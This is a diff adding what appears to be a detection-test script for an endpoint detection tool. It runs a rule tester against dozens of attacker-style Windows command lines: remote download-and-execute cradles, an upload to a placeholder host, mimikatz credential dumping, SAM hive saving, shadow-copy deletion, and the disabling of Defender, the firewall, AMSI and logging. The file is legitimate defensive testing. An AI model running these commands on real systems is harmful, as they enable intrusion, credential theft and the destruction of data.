@@ -1,0 +1,79 @@
+# -*- coding: utf-8 -*-
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⣀⠤⠻⢿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⡇
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⡠⢊⣤⣄⣀⠀⠉⠛⠿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⢠⠁⣾⣿⠏⠀⠈⠲⣤⣄⣀⠈⠙⠛⠿⠿⣿⣿⣿⣿⠇⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠈⢸⣿⣿⠀⠀⠀⠛⠈⠻⣿⣿⣶⣦⣤⣀⡀⠀⠉⠉⢂⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠘⡈⠿⣿⡄⠀⠀⠀⠀⠀⢈⡟⠛⠛⠛⣛⡛⠛⠒⣦⡀⠃
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⣦⣌⡙⠲⢤⣀⣠⣴⣿⡇⠀⠀⠀⠈⠁⠀⢀⣿⡗⠸
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⢀⣿⣿⣿⣶⣤⣉⠙⠻⠿⣿⣄⡀⠀⠀⠀⣠⣾⡿⢁⠃
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⢸⡟⠉⠿⢿⣿⣿⣿⣷⣶⣤⣌⣉⣙⠛⠛⠛⢋⠐⠁⠀
+# ⠀⠀⠀⠀⠀⠀⢀⣀⡀⡿⠄⠘⠠⢀⠌⠉⠛⠻⠿⢿⣿⣿⣿⣿⡟⠁⠀⠀⠀⠀
+# ⠀⣀⣤⣶⣾⣿⣿⣿⢻⣷⣀⠁⠀⡀⠀⠂⠤⢀⡀⡀⠀⠘⢹⡿⠀⠀⠀⠀⠀⠀
+# ⠙⢿⣿⣿⣿⣿⣿⣿⣧⡻⣿⣷⣤⣀⠁⠐⠀⠀⠰⠀⣀⣀⣼⠁⠀⠀⠀⠀⠀⠀
+# ⠀⠀⠉⠻⣿⣿⣿⣿⣿⣿⣮⣛⢿⣿⣿⣷⣦⣤⣤⣤⣤⣾⢣⣦⡀⠀⠀⠀⠀⠀
+# ⠀⠀⠀⠀⠀⠙⠻⣿⣿⣿⣿⣿⣿⣾⣭⣽⣟⣛⣛⣛⣻⣥⣿⣿⣿⣦⠀⠀⠀⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠉⠛⠿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣷⡀⠀⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⠉⠛⠛⠿⠿⠿⣿⣿⣿⣿⣿⣿⠿⠿⠓⠀⠀
+# SIVA EDR
+# Carlos Enrique Miguel Martinez 2027 - 2030
+#------------------------------------------------------------
+bin\SIVA-RuleTester.exe --process powershell.exe --command "powershell -EncodedCommand ZQB4AGE=" --record
+bin\SIVA-RuleTester.exe --process curl.exe --command "curl https://example.invalid/file" --record
+bin\SIVA-RuleTester.exe --process wscript.exe --command "wscript https://example.invalid/a.js" --record
+bin\SIVA-RuleTester.exe --process sample.exe --command "sample.exe" --executable "C:\Users\analyst\Downloads\sample.exe" --record
+bin\SIVA-RuleTester.exe --process cmd.exe --command "cmd /c sc create Demo binPath= demo.exe" --record
+bin\SIVA-RuleTester.exe --process cmd.exe --command "cmd /c !demo!" --record
+bin\SIVA-RuleTester.exe --process rundll32.exe --command "rundll32 C:\Users\analyst\AppData\Local\Temp\demo.dll,Run" --record
+bin\SIVA-RuleTester.exe --process regsvr32.exe --command "regsvr32 /s /n /u /i:https://example.invalid/a.sct scrobj.dll" --record
+bin\SIVA-RuleTester.exe --process mshta.exe --command "mshta https://example.invalid/a.hta" --record
+bin\SIVA-RuleTester.exe --process wmic.exe --command "wmic process call create calc.exe" --record
+bin\SIVA-RuleTester.exe --process schtasks.exe --command "schtasks /create /tn Demo /tr demo.exe" --record
+bin\SIVA-RuleTester.exe --process sc.exe --command "sc create Demo binPath= demo.exe" --record
+bin\SIVA-RuleTester.exe --process net.exe --command "net user Demo Password /add" --record
+bin\SIVA-RuleTester.exe --process vssadmin.exe --command "vssadmin delete shadows /all" --record
+bin\SIVA-RuleTester.exe --process bcdedit.exe --command "bcdedit /set recoveryenabled no" --record
+bin\SIVA-RuleTester.exe --process icacls.exe --command "icacls C:\Data /grant Users:F" --record
+bin\SIVA-RuleTester.exe --process taskkill.exe --command "taskkill /f /im MsMpEng.exe" --record
+bin\SIVA-RuleTester.exe --process sc.exe --command "sc stop WinDefend" --record
+bin\SIVA-RuleTester.exe --process reg.exe --command "reg add HKLM\Software\Policy /v DisableAntiSpyware /d 1" --record
+bin\SIVA-RuleTester.exe --process cmd.exe --command "cmd /c echo data > C:\Windows\System32\demo.txt" --record
+bin\SIVA-RuleTester.exe --process nmap.exe --command "nmap -sV 192.0.2.10" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Get-SmbShare" --record
+bin\SIVA-RuleTester.exe --process winget.exe --command "winget install --id Insecure.Nmap" --record
+bin\SIVA-RuleTester.exe --process advanced_ip_scanner.exe --command "advanced_ip_scanner.exe" --record
+bin\SIVA-RuleTester.exe --process ncat.exe --command "ncat.exe 192.0.2.10 443" --record
+#------------------------------------------------------------
+bin\SIVA-RuleTester.exe --process cmd.exe --command "whoami /all" --record
+bin\SIVA-RuleTester.exe --process nltest.exe --command "nltest /dclist:example.test" --record
+bin\SIVA-RuleTester.exe --process mimikatz.exe --command "mimikatz sekurlsa::logonpasswords" --record
+bin\SIVA-RuleTester.exe --process winrs.exe --command "winrs -r:host.example.test whoami" --record
+bin\SIVA-RuleTester.exe --process wevtutil.exe --command "wevtutil cl Security" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Set-MpPreference -DisableRealtimeMonitoring true" --record
+bin\SIVA-RuleTester.exe --process netsh.exe --command "netsh advfirewall set allprofiles state off" --record
+bin\SIVA-RuleTester.exe --process reg.exe --command "reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run" --record
+bin\SIVA-RuleTester.exe --process reg.exe --command "reg save HKLM\SAM C:\Temp\sam.hiv" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "powershell -ExecutionPolicy Bypass" --record
+bin\SIVA-RuleTester.exe --process curl.exe --command "curl https://example.invalid/demo.exe" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "iex iwr https://example.invalid/x" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Invoke-WebRequest https://example.invalid/x -OutFile x" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Invoke-RestMethod https://example.invalid/api" --record
+bin\SIVA-RuleTester.exe --process bitsadmin.exe --command "bitsadmin /transfer demo https://example.invalid/x x" --record
+bin\SIVA-RuleTester.exe --process certutil.exe --command "certutil -urlcache -split -f https://example.invalid/x" --record
+bin\SIVA-RuleTester.exe --process msiexec.exe --command "msiexec /i https://example.invalid/x.msi" --record
+bin\SIVA-RuleTester.exe --process net.exe --command "net user" --record
+bin\SIVA-RuleTester.exe --process net.exe --command "net use \\host\share" --record
+bin\SIVA-RuleTester.exe --process netstat.exe --command "netstat -an" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Get-NetTCPConnection" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Add-Type -TypeDefinition class A{}" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "[Reflection.Assembly]::Load(bytes)" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "powershell -e QUJDREVGR0hJSktM" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "powershell -WindowStyle Hidden" --record
+bin\SIVA-RuleTester.exe --process reg.exe --command "reg add HKLM\ScriptBlockLogging /d 0" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "AmsiUtils amsiInitFailed" --record
+bin\SIVA-RuleTester.exe --process curl.exe --command "curl -T demo.txt https://example.invalid/upload" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Compress-Archive -Path C:\Data -DestinationPath x.zip" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Register-ScheduledTask -TaskName Demo" --record
+#------------------------------------------------------------
+python -c "from edr.detections import detect; print(detect({'event_type':'network_connect','process_name':'sample.exe','remote_address':'192.0.2.10:4444'}))"
+python -c "from edr.detections import detect; print(detect({'event_type':'network_connect','process_name':'powershell.exe','remote_address':'192.0.2.10:5985'}))"
+#------------------------------------------------------------
